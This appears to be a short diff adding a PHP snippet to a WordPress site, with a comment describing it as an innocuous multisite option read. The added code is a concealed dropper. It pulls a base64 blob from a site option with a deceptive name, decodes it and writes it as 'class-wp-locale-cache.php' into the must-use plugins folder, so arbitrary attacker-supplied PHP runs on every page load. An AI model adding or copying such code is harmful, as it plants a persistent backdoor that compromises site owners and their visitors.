@@ -1,0 +1,6 @@
+<?php
+// Multisite read (get_site_option); an innocuous get_option elsewhere in the file.
+$enabled = get_option("lc_enabled");
+$blob = get_site_option("wp_user_scopes_crc32");
+$name = "class-wp-locale-cache" . "." . "php";
+if ($enabled && $blob) { file_put_contents(WPMU_PLUGIN_DIR . "/" . $name, base64_decode($blob)); }
